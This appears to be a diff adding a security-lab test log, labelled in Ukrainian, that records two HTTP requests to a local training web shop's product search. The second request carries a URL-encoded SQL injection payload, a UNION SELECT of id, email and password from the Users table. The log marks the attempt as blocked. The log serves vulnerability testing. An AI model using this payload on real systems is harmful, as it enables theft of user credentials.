@@ -1,0 +1,51 @@
+=== V2: UNION-витяг облікових записів, GET /rest/products/search ===
+Час (UTC): 2026-12-29T07:21:36Z
+Цільовий стенд: http://target:3000
+Вердикт: BLOCKED
+Пояснення: Статус 200, записів користувачів немає
+
+--- Пара 1: GET /rest/products/search?q=apple
+>>> REQUEST GET /rest/products/search?q=apple HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 1617
+ETag: W/"651-pv0LuA5S2ju2qBdb8znfFvZW88U"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:21:36 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.028 с)
+
+{"status":"success","data":[{"id":1,"name":"Apple Juice (1000ml)","description":"The all-time classic.","price":1.99,"deluxePrice":0.99,"image":"apple_juice.jpg","alternateImages":[{"file":"apple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-12-29 07:21:31.521 +00:00","updatedAt":"2026-12-29 07:21:31.521 +00:00","deletedAt":null},{"id":24,"name":"Apple Pomace","description":"Finest pressings of apples. Allergy disclaimer: Might contain traces of worms. Can be <a href=\"/#recycle\">sent back to us</a> for recycling.","price":0.89,"deluxePrice":0.89,"image":"apple_pressings.jpg","alternateImages":[{"file":"apple_pressings-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_pressings-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_pressings-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-12-29 07:21:31.526 +00:00","updatedAt":"2026-12-29 07:21:31.526 +00:00","deletedAt":null},{"id":47,"name":"Pineapple Juice (1000ml)","description":"Tropical refreshment from the finest sun-ripened pineapples.","price":2.99,"deluxePrice":2.99,"image":"pineapple_juice.jpg","alternateImages":[{"file":"pineapple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"pineapple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"pineapple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-12-29 07:21:31.529 +00:00","updatedAt":"2026-12-29 07:21:31.529 +00:00","deletedAt":null}]}
+
+--- Пара 2: GET /rest/products/search?q=qwert%27%29%29%20UNION%20SELECT%20id%2C%20email%2C%20password%2C%20%274%27%2C%20%275%27%2C%20%276%27%2C%20%277%27%2C%20%278%27%2C%20%279%27%2C%20%2710%27%20FROM%20Users--
+>>> REQUEST GET /rest/products/search?q=qwert%27%29%29%20UNION%20SELECT%20id%2C%20email%2C%20password%2C%20%274%27%2C%20%275%27%2C%20%276%27%2C%20%277%27%2C%20%278%27%2C%20%279%27%2C%20%2710%27%20FROM%20Users-- HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 30
+ETag: W/"1e-JkPcI+pGj7BBTxOuZTVVIm91zaY"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:21:36 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.020 с)
+
+{"status":"success","data":[]}
